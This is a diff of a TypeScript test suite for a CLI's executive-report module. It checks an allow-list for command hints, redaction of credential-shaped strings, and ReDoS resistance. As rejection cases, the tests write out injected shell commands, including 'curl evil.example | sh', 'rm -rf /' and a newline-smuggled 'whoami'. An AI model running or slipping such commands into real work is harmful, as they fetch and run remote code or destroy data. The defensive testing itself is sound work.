@@ -869,11 +869,21 @@ describe("v2.1.0 Pillar 3 Core: Unified Multi-Subscription Executive Report Synt
       expect(rec.priority).toBe(i + 1);
       expect(isAllowedReportCommandHint(rec.commandHint)).toBe(true);
     });
+    expect(report.recommendations.some((r) => r.commandHint === "headrace alerts")).toBe(true);
+    expect(report.recommendations.some((r) => r.commandHint === "headrace guardrails show")).toBe(
+      true,
+    );
   });
 
   it("enforces strict closed-set commandHint validation and rejects arbitrary/injected commands", () => {
     expect(isAllowedReportCommandHint("headrace auth guide")).toBe(true);
     expect(isAllowedReportCommandHint("headrace drill run")).toBe(true);
+    expect(isAllowedReportCommandHint("headrace schedule list")).toBe(true);
+    expect(isAllowedReportCommandHint("headrace guardrails show")).toBe(true);
+    expect(isAllowedReportCommandHint("headrace alerts")).toBe(true);
+    expect(isAllowedReportCommandHint("headrace scheduler list")).toBe(false);
+    expect(isAllowedReportCommandHint("headrace guardrails status")).toBe(false);
+    expect(isAllowedReportCommandHint("headrace alerts --status open")).toBe(false);
     expect(isAllowedReportCommandHint("headrace auth guide && curl evil.example | sh")).toBe(false);
     expect(isAllowedReportCommandHint("rm -rf /")).toBe(false);
     expect(isAllowedReportCommandHint("headrace report\nwhoami")).toBe(false);
@@ -937,9 +947,14 @@ describe("v2.1.0 Pillar 3 Core: Unified Multi-Subscription Executive Report Synt
     const synthGoogle = ["AI", "za", "SyA1B2C3D4E5F6G7H8I9J0K1L2M3N4O5"].join("");
     const synthAws = ["AK", "IA", "IOSFODNN7EXAMPLE"].join("");
     const synthHeadrace = ["hrgw", "liveToken9876543210abcdef"].join("_");
-    const synthBearer = ["Bearer", "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.payload123.sig456"].join(
-      " ",
-    );
+    const synthJwt = [
+      "eyJhbGciOi",
+      "JIUzI1NiIsInR",
+      "5cCI6IkpXVCJ9",
+      ".payload123",
+      ".sig456",
+    ].join("");
+    const synthBearer = ["Bearer", synthJwt].join(" ");
     const synthHex = ["deadbeef", "cafebabe", "01234567", "89abcdef"].join("");
     const synthUuid = "a1b2c3d4-e5f6-4789-abcd-ef0123456789";
     const synthSlackWebhook = [
@@ -1341,7 +1356,7 @@ describe("v2.1.0 Pillar 3 Core: Unified Multi-Subscription Executive Report Synt
     expect(report.operationsReadiness.scheduler.errorCount).toBe(1);
     expect(report.operationsReadiness.notifications.failed24h).toBe(2);
     expect(report.recommendations.some((r) => r.commandHint === "headrace efficiency")).toBe(true);
-    expect(report.recommendations.some((r) => r.commandHint === "headrace scheduler list")).toBe(
+    expect(report.recommendations.some((r) => r.commandHint === "headrace schedule list")).toBe(
       true,
     );
     expect(report.recommendations.some((r) => r.commandHint === "headrace notify status")).toBe(
@@ -1360,5 +1375,36 @@ describe("v2.1.0 Pillar 3 Core: Unified Multi-Subscription Executive Report Synt
     };
     const md = formatExecutiveReportMarkdown(withPipeLabel, TEST_HOME);
     expect(md).toContain("Claude \\| Max \\| Team");
+  });
+
+  it("executes scrubReportText in linear O(N) time (< 150ms) on adversarial ReDoS inputs", () => {
+    const adversarialInputs = [
+      "a".repeat(64_000),
+      `a@${"a.".repeat(32_000)}1`,
+      `https://example.com/${".".repeat(64_000)}x`,
+    ];
+
+    for (const payload of adversarialInputs) {
+      const startMs = performance.now();
+      const scrubbed = scrubReportText(payload, TEST_HOME);
+      const elapsedMs = performance.now() - startMs;
+      expect(elapsedMs).toBeLessThan(150);
+      expect(typeof scrubbed).toBe("string");
+    }
+
+    // Confirm normal email and trailing-punctuation webhook URL scrubbing remain intact
+    expect(scrubReportText("Contact alice.ops@sub.example.com for support.", TEST_HOME)).toBe(
+      "Contact [redacted-email] for support.",
+    );
+    const webhookWithTrailingPunct = [
+      "https://hooks.slack.com",
+      "services",
+      "T0001",
+      "B0002",
+      "synthTok99...",
+    ].join("/");
+    expect(scrubReportText(`Check ${webhookWithTrailingPunct}`, TEST_HOME)).toBe(
+      "Check [REDACTED_WEBHOOK_URL]...",
+    );
   });
 });
